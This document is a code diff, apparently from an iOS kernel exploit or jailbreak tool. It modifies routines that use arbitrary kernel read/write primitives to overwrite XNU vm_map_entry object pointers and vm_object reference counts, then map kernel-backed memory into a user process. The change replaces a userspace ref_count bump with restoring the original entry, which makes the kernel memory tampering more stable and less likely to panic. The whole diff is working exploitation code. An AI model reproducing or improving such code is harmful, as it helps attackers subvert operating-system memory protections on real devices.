@@ -350,15 +350,25 @@ static bool vm_is_v2_submap(uint64_t cand)
     return false;
 }
 
-static void vm_rollback_refcount(uint64_t objAddr, BOOL *bumpedRef)
+static bool vm_restore_copy_entry_object(bool isV2, uint64_t nextAddr, uint64_t origObjRaw, uint32_t origOD)
 {
-    if (!bumpedRef || !*bumpedRef) return;
-    for (int rTry = 0; rTry < 4; rTry++) {
-        uint32_t rc = kread32(objAddr + off_vm_object_ref_count);
-        if (rc <= 1 || rc > 0x00100001u) break;
-        if (kwrite32_expected(objAddr + off_vm_object_ref_count, rc, rc - 1)) break;
+    if (isV2) {
+        const uint64_t v2ObjOff = 0x28ULL;
+        kwrite64(nextAddr + v2ObjOff, origObjRaw);
+        return (kread64(nextAddr + v2ObjOff) == origObjRaw);
     }
-    *bumpedRef = NO;
+    const uint64_t odOff = offsetof(struct vm_map_entry, vme_object_or_delta);
+    if (terminus_is_active()) {
+        kwrite32(nextAddr + odOff, origOD);
+    } else {
+        uint8_t blk[EARLY_KRW_LENGTH];
+        kreadbuf(nextAddr + VME_BLOCK_HI, blk, sizeof(blk));
+        memcpy(blk + (odOff - VME_BLOCK_HI), &origOD, sizeof(origOD));
+        early_kwrite32bytes(nextAddr + VME_BLOCK_HI, blk);
+    }
+    uint32_t checkOD = 0;
+    kreadbuf(nextAddr + odOff, &checkOD, sizeof(checkOD));
+    return (checkOD == origOD);
 }
 
 static struct VMObject vm_get_object_impl(uint64_t map, uint64_t address, uint64_t knownEntry,
@@ -923,33 +933,19 @@ static struct VMShmem vm_create_shmem_with_object_locked(struct VMObject *object
         return shmem;
     }
 
-    uint64_t liveSize = 0;
-    uint32_t refCount = 0;
-    BOOL bumpedRef = NO;
-    for (int bumpTry = 0; bumpTry < 4; bumpTry++) {
-        liveSize = kread64(object->address + off_vm_object_vo_un1_vou_size);
-        refCount = kread32(object->address + off_vm_object_ref_count);
-        if (liveSize < PAGE_SIZE || liveSize > 0x200000000ULL ||
-            pageObjectOffset >= liveSize ||
-            (liveSize - pageObjectOffset) < PAGE_SIZE ||
-            refCount == 0 || refCount > 0x00100000u) {
-            vm_set_diag_fail("obj liveSize=0x%llx refCount=%u off=0x%llx",
-                             (unsigned long long)liveSize, refCount, (unsigned long long)pageObjectOffset);
-            mach_vm_deallocate(mach_task_self_, localAddr, PAGE_SIZE);
-            if (MACH_PORT_VALID(memoryObject)) {
-                mach_port_deallocate(mach_task_self_, memoryObject);
-            }
-            return shmem;
-        }
-        if (kwrite32_expected(object->address + off_vm_object_ref_count, refCount, refCount + 1)) {
-            refCount = refCount + 1;
-            bumpedRef = YES;
-            break;
-        }
-    }
-    if (!bumpedRef) {
-        vm_set_diag_fail("refCount cas failed obj=0x%llx rc=%u",
-                         (unsigned long long)object->address, refCount);
+    // Read-only liveness/bounds validation: never mutate shared vm_object->ref_count
+    // from userspace without vm_object->Lock. mach_vm_map acquires/releases real
+    // kernel references on cleanObjAddr inside XNU, and nextAddr is restored back
+    // to origObjRaw/origOD immediately afterward so tearing down memoryObject/localAddr
+    // leaves zero phantom references and zero anonymous object leaks.
+    uint64_t liveSize = kread64(object->address + off_vm_object_vo_un1_vou_size);
+    uint32_t refCount = kread32(object->address + off_vm_object_ref_count);
+    if (liveSize < PAGE_SIZE || liveSize > 0x200000000ULL ||
+        pageObjectOffset >= liveSize ||
+        (liveSize - pageObjectOffset) < PAGE_SIZE ||
+        refCount == 0 || refCount > 0x00100000u) {
+        vm_set_diag_fail("obj liveSize=0x%llx refCount=%u off=0x%llx",
+                         (unsigned long long)liveSize, refCount, (unsigned long long)pageObjectOffset);
         mach_vm_deallocate(mach_task_self_, localAddr, PAGE_SIZE);
         if (MACH_PORT_VALID(memoryObject)) {
             mach_port_deallocate(mach_task_self_, memoryObject);
@@ -1000,9 +996,9 @@ static struct VMShmem vm_create_shmem_with_object_locked(struct VMObject *object
         if (checkPtr != cleanObjAddr) {
             vm_set_diag_fail("v2 obj write mismatch got=0x%llx want=0x%llx",
                              (unsigned long long)checkPtr, (unsigned long long)cleanObjAddr);
-            vm_rollback_refcount(object->address, &bumpedRef);
+            bool restoredOrig = vm_restore_copy_entry_object(isV2, nextAddr, origObjRaw, origOD);
             mach_vm_deallocate(mach_task_self_, localAddr, PAGE_SIZE);
-            if (MACH_PORT_VALID(memoryObject)) {
+            if (MACH_PORT_VALID(memoryObject) && restoredOrig) {
                 mach_port_deallocate(mach_task_self_, memoryObject);
                 memoryObject = MACH_PORT_NULL;
             }
@@ -1023,9 +1019,9 @@ static struct VMShmem vm_create_shmem_with_object_locked(struct VMObject *object
         uint32_t check = 0;
         kreadbuf(nextAddr + odOff, &check, sizeof(check));
         if (check != newOD) {
-            vm_rollback_refcount(object->address, &bumpedRef);
+            bool restoredOrig = vm_restore_copy_entry_object(isV2, nextAddr, origObjRaw, origOD);
             mach_vm_deallocate(mach_task_self_, localAddr, PAGE_SIZE);
-            if (MACH_PORT_VALID(memoryObject)) {
+            if (MACH_PORT_VALID(memoryObject) && restoredOrig) {
                 mach_port_deallocate(mach_task_self_, memoryObject);
                 memoryObject = MACH_PORT_NULL;
             }
@@ -1103,31 +1099,20 @@ static struct VMShmem vm_create_shmem_with_object_locked(struct VMObject *object
         vm_set_diag_fail("mach_vm_map failed kr=0x%x (%s)", ret, mach_error_string(ret));
         printf("[DS][%s:%d] mach_vm_map failed: %s\n", __FUNCTION__, __LINE__, mach_error_string(ret));
         mappedAddr = 0;
-        // Restore original vme_object BEFORE tearing down memoryObject
-        // and rolling back the manual refCount bump, so XNU doesn't double-drop
-        // object->address.
-        if (isV2) {
-            kwrite64(nextAddr + 0x28ULL, origObjRaw);
-        } else {
-            const uint64_t odOff = offsetof(struct vm_map_entry, vme_object_or_delta);
-            if (terminus_is_active()) {
-                kwrite32(nextAddr + odOff, origOD);
-            } else {
-                uint8_t blk[EARLY_KRW_LENGTH];
-                kreadbuf(nextAddr + VME_BLOCK_HI, blk, sizeof(blk));
-                memcpy(blk + (odOff - VME_BLOCK_HI), &origOD, sizeof(origOD));
-                early_kwrite32bytes(nextAddr + VME_BLOCK_HI, blk);
-            }
-        }
-        if (MACH_PORT_VALID(memoryObject)) {
-            mach_port_deallocate(mach_task_self_, memoryObject);
-            memoryObject = MACH_PORT_NULL;
-        }
-        // Undo the manual ref bump — otherwise target keeps a phantom reference
-        // and later hits vm_page_validate_no_references panic.
-        vm_rollback_refcount(object->address, &bumpedRef);
     }
-    (void)bumpedRef;
+
+    // Restore the temporary copy entry back to origObjRaw/origOD BEFORE tearing
+    // down memoryObject and localAddr, so XNU drops origObjRaw cleanly (no leak)
+    // and never drops a reference on cleanObjAddr. mappedAddr holds the sole
+    // kernel-acquired reference to cleanObjAddr until mach_vm_deallocate(mappedAddr).
+    bool restoredOrig = vm_restore_copy_entry_object(isV2, nextAddr, origObjRaw, origOD);
+    if (MACH_PORT_VALID(memoryObject) && restoredOrig) {
+        mach_port_deallocate(mach_task_self_, memoryObject);
+        memoryObject = MACH_PORT_NULL;
+    } else if (!restoredOrig) {
+        NSLog(@"[DS] WARN copy entry restore failed (next=0x%llx) — retaining memoryObject port to avoid object drop",
+              (unsigned long long)nextAddr);
+    }
 
     ret = mach_vm_deallocate(mach_task_self_, localAddr, PAGE_SIZE);
     if (ret != KERN_SUCCESS)
